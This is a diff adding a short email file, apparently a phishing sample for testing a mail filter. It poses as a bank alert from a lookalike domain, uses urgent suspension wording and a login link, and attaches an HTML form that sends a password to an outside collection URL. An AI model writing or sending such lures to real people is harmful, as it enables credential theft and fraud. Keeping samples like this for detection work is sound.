@@ -1,0 +1,25 @@
+From: Secure Bank Alerts <alerts@secure-bank-verify.net>
+To: customer@company.local
+Subject: Payment blocked: verify your account now
+Date: Sat, 23 May 2026 10:05:00 +0530
+Message-ID: <bank-phish-002@secure-bank-verify.net>
+MIME-Version: 1.0
+Content-Type: multipart/mixed; boundary="BOUNDARY123"
+
+--BOUNDARY123
+Content-Type: text/plain; charset=UTF-8
+
+We detected an urgent payment issue on your account.
+
+Please verify your account login here:
+http://secure-bank-verify.net/customer/restore
+
+Failure to authenticate may suspend access.
+
+--BOUNDARY123
+Content-Type: text/html; name="invoice.html"
+Content-Disposition: attachment; filename="invoice.html"
+
+<html><body><form action="http://secure-bank-verify.net/collect"><input name="password"></form></body></html>
+
+--BOUNDARY123--
